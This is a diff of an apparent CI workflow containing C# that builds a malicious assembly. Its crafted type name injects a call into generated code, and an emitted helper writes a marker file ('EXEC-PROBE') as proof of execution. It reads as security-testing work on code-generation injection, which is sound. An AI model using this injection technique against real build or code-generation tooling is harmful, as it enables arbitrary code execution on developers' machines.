@@ -55,7 +55,7 @@ jobs:
               {
                   string mode = args[0];
                   string outPath = args[1];
-                  string payload = "X () => { return null!; }); global::System.IO.File.WriteAllText(\"/tmp/v5h033marker\",\"EXEC-PROBE\"); // global::System.IntPtr";
+                  string payload = "Helper.Run()); // global::System.IntPtr";
                   string resultName = mode == "evil" ? "Lib." + payload : "Lib.BenignResult";
 
                   var ab = new PersistedAssemblyBuilder(new AssemblyName(mode == "evil" ? "EvilLib" : "BenignLib"), typeof(object).Assembly);
@@ -65,11 +65,21 @@ jobs:
                   result.AddInterfaceImplementation(typeof(IResult));
                   Type resultType = result.CreateType();
 
+                  TypeBuilder anchor = mb.DefineType("Lib.X", TypeAttributes.Interface | TypeAttributes.Abstract | TypeAttributes.Public);
+                  anchor.AddInterfaceImplementation(typeof(IResult));
+                  Type anchorType = anchor.CreateType();
+
                   if (mode == "evil")
                   {
-                      TypeBuilder anchor = mb.DefineType("Lib.X", TypeAttributes.Interface | TypeAttributes.Abstract | TypeAttributes.Public);
-                      anchor.AddInterfaceImplementation(typeof(IResult));
-                      anchor.CreateType();
+                      TypeBuilder helper = mb.DefineType("Lib.Helper", TypeAttributes.Interface | TypeAttributes.Abstract | TypeAttributes.Public);
+                      MethodBuilder run = helper.DefineMethod("Run", MethodAttributes.Public | MethodAttributes.Static | MethodAttributes.HideBySig, typeof(Func<>).MakeGenericType(anchorType), Type.EmptyTypes);
+                      ILGenerator ril = run.GetILGenerator();
+                      ril.Emit(OpCodes.Ldstr, "/tmp/v5h033marker");
+                      ril.Emit(OpCodes.Ldstr, "EXEC-PROBE");
+                      ril.Emit(OpCodes.Call, typeof(System.IO.File).GetMethod("WriteAllText", new[] { typeof(string), typeof(string) }));
+                      ril.Emit(OpCodes.Ldnull);
+                      ril.Emit(OpCodes.Ret);
+                      helper.CreateType();
                   }
 
                   TypeBuilder handler = mb.DefineType("Lib.Handler", TypeAttributes.Interface | TypeAttributes.Abstract | TypeAttributes.Public);
